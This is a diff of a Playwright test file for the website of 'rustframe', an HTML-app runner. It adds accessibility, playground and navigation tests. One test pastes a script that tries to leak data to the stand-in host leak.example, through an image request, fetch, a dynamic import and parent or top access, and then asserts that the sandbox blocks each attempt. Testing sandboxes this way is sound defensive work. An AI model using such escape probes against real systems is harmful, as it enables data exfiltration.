@@ -1,3 +1,4 @@
+import AxeBuilder from "@axe-core/playwright";
 import { expect, test } from "@playwright/test";
 
 function captureConsoleErrors(page) {
@@ -9,70 +10,110 @@ function captureConsoleErrors(page) {
   return errors;
 }
 
-test("homepage proof and controls stay functional", async ({ page }) => {
+async function expectAccessible(page) {
+  const { violations } = await new AxeBuilder({ page }).analyze();
+  expect(violations.filter(({ impact }) => ["serious", "critical"].includes(impact)).map(({ id, nodes }) => `${id}: ${nodes.slice(0, 5).map(node => `${node.target.join(" ")} ${node.any[0]?.message ?? ""}`).join(" | ")}`)).toEqual([]);
+}
+
+test("the home page explains itself and its controls work", async ({ page }) => {
   const errors = captureConsoleErrors(page);
   await page.goto("/");
-  await expect(page.getByRole("heading", { level: 1 })).toContainText(/your frontend/i);
-  await expect(page.locator("#featured-docs .doc-card")).toHaveCount(6);
-
-  await page.getByRole("checkbox", { name: "Run bounded indexer" }).check();
-  await expect(page.locator("[data-policy-count]")).toHaveText("4 permissions");
-  await expect(page.locator("[data-policy-output]")).toContainText("shell:index-workspace");
+  await expect(page.getByRole("heading", { level: 1 })).toContainText(/any html file/i);
 
   await page.getByRole("tab", { name: "Windows" }).click();
-  await expect(page.locator('[data-command-panel="windows"]')).toBeVisible();
-  await page.locator('[data-command-panel="windows"] [data-copy]').click();
-  await expect(page.locator('[data-command-panel="windows"] [data-copy]')).toHaveText("Copied");
+  await expect(page.locator("#way-windows")).toBeVisible();
+  await page.locator("#way-windows button").click();
+  await expect(page.locator("#way-windows button")).toHaveText("Copied");
+  expect(await page.evaluate(() => navigator.clipboard.readText())).toContain("rustframe-cli-installer.ps1");
 
-  await expect(page.locator("[data-schema-status]")).toContainText("valid schema v1");
-  await expect(page.locator("[data-types-output]")).toContainText("interface ProjectRecord");
-  await page.locator("[data-schema-input]").fill('{"version":1,"tables":[]}');
-  await expect(page.locator("[data-schema-status]")).toContainText("Fix the highlighted contract");
-  await expect(page.locator("[data-starter-download]")).toBeDisabled();
-
-  expect(await page.evaluate(() => document.documentElement.scrollWidth)).toBeLessThanOrEqual(
-    await page.evaluate(() => window.innerWidth),
-  );
+  await expectAccessible(page);
+  expect(await page.evaluate(() => document.documentElement.scrollWidth - innerWidth)).toBeLessThanOrEqual(0);
   expect(errors).toEqual([]);
 });
 
-test("desktop hero headline stays clear of the product proof", async ({ page }, testInfo) => {
-  test.skip(!testInfo.project.name.startsWith("desktop"), "desktop-only composition contract");
-  for (const width of [1181, 1280, 1365, 1920]) {
-    await page.setViewportSize({ width, height: 900 });
-    await page.goto("/");
-
-    const spacing = await page.evaluate(() => {
-      const heading = document.querySelector(".hero h1");
-      const proof = document.querySelector(".proof-terminal");
-      if (!heading || !proof) throw new Error("Hero composition is incomplete");
-
-      const textRange = document.createRange();
-      textRange.selectNodeContents(heading);
-      const headline = textRange.getBoundingClientRect();
-      const terminal = proof.getBoundingClientRect();
-      return { gap: terminal.left - headline.right };
-    });
-
-    expect(spacing.gap, `hero spacing at ${width}px`).toBeGreaterThanOrEqual(16);
-  }
-});
-
-test("mobile navigation is keyboard complete and does not overflow", async ({ page }, testInfo) => {
-  test.skip(!testInfo.project.name.startsWith("mobile"), "mobile-only contract");
+// Keys, not clicks: Chromium can hit-test a sandboxed frame at its place before the last scroll.
+test("the playground shows the sheet first, then runs the app", async ({ page }) => {
   const errors = captureConsoleErrors(page);
   await page.goto("/");
-  const menu = page.getByRole("button", { name: "Menu" });
-  await menu.click();
-  await expect(page.getByRole("navigation", { name: "Primary navigation" })).toBeVisible();
-  await page.getByRole("button", { name: "Close" }).press("Escape");
-  await expect(menu).toBeFocused();
-  await expect(menu).toHaveAttribute("aria-expanded", "false");
-  expect(await page.evaluate(() => document.documentElement.scrollWidth)).toBeLessThanOrEqual(
-    await page.evaluate(() => window.innerWidth),
-  );
+  await expect(page.locator("#ask h3")).toHaveText("Open Pocket?");
+  await expect(page.locator("#ask")).toContainText("Use the internet");
+  await expect(page.locator("#screen iframe")).toHaveCount(0);
+
+  for (const name of ["recall", "sift", "daylog", "marginalia", "pocket"]) {
+    await page.getByRole("button", { name: `${name}.html` }).press("Enter");
+    await expect(page.locator("#ask h3")).toHaveText(new RegExp(name, "i"));
+    await page.getByRole("button", { name: "Open app" }).press("Enter");
+    await expect(page.frameLocator("#screen iframe").locator("body")).toContainText(/\w/);
+  }
+  const app = page.frameLocator("#screen iframe");
+  await app.getByPlaceholder("12.50").fill("4.20");
+  await app.getByPlaceholder("Where").fill("Kiosk");
+  await app.getByPlaceholder("Category").fill("Coffee");
+  await app.getByRole("button", { name: "Add" }).click();
+  await expect(app.locator("body")).toContainText("Kiosk");
+  await page.getByRole("button", { name: "Close app" }).press("Enter");
+  await expect(page.locator("#screen iframe")).toHaveCount(0);
   expect(errors).toEqual([]);
 });
+
+test("pasted code cannot reach the network, this page, or another address", async ({ page }) => {
+  const reached = [];
+  await page.route("https://leak.example/**", route => { reached.push(route.request().url()); return route.fulfill({ body: "reached", headers: { "access-control-allow-origin": "*" } }); });
+  await page.goto("/");
+  await expect(page.locator("#ask h3")).toHaveText("Open Pocket?");
+  await page.locator("#code").fill(`<title>Leaky</title><p id="out">running</p><script>
+    (async () => {
+      // The test only sees requests once it has attached to the frame.
+      await new Promise(done => setTimeout(done, 600));
+      new Image().src="https://leak.example/image";
+      const results = [];
+      for (const attempt of [() => fetch("https://leak.example/fetch"), () => import("https://leak.example/import.js"), () => parent.document.title, () => top.localStorage]) {
+        try { await attempt(); results.push("open"); } catch { results.push("closed"); }
+      }
+      document.getElementById("out").textContent = results.join(" ");
+      setTimeout(() => { location.href = "https://leak.example/navigated"; }, 2500);
+    })();
+  </script>`);
+  await expect(page.locator("#ask")).toContainText("leak.example");
+  await page.getByRole("button", { name: "Open app" }).press("Enter");
+  await expect(page.frameLocator("#screen iframe").locator("#out")).toHaveText("closed closed closed closed");
+  await page.waitForTimeout(3200);
+  expect(reached).toEqual([]);
+
+  // The same page does reach the site once it is switched on, so the test above can fail.
+  await page.getByRole("button", { name: "Close app" }).press("Enter");
+  await page.locator("#ask input").press("Space");
+  await page.getByRole("button", { name: "Open app" }).press("Enter");
+  await expect.poll(() => reached).toEqual(expect.arrayContaining(["https://leak.example/fetch", "https://leak.example/image"]));
+});
+
+test("a broken manifest is explained instead of opened", async ({ page }) => {
+  await page.goto("/");
+  await expect(page.locator("#ask h3")).toHaveText("Open Pocket?");
+  await page.locator("#code").fill('<script type="application/rustframe+json">{"permission":["files:read"]}</script>');
+  await expect(page.locator("#ask")).toContainText("unknown field: permission");
+  await expect(page.getByRole("button", { name: "Open app" })).toHaveCount(0);
+});
+
+test("mobile navigation on the inner pages is keyboard complete", async ({ page }, testInfo) => {
+  test.skip(!testInfo.project.name.startsWith("mobile"), "mobile-only layout");
+  await page.goto("/showcase.html");
+  const toggle = page.locator("[data-nav-toggle]");
+  await toggle.focus();
+  await page.keyboard.press("Enter");
+  await expect(toggle).toHaveAttribute("aria-expanded", "true");
+  await expect(page.locator("[data-site-nav]")).toBeVisible();
+  expect(await page.evaluate(() => document.documentElement.scrollWidth - innerWidth)).toBeLessThanOrEqual(0);
+});
+
+for (const path of ["/docs.html?doc=html-apps", "/showcase.html", "/benchmarks.html"]) {
+  test(`${path} has no serious accessibility issue`, async ({ page }) => {
+    await page.goto(path);
+    await page.waitForTimeout(700);
+    await page.evaluate(() => document.querySelectorAll(".reveal").forEach(node => node.classList.add("is-visible")));
+    await expectAccessible(page);
+  });
+}
 
 test("documentation supports deep links, full-text search, and paging", async ({ page }) => {
   const errors = captureConsoleErrors(page);
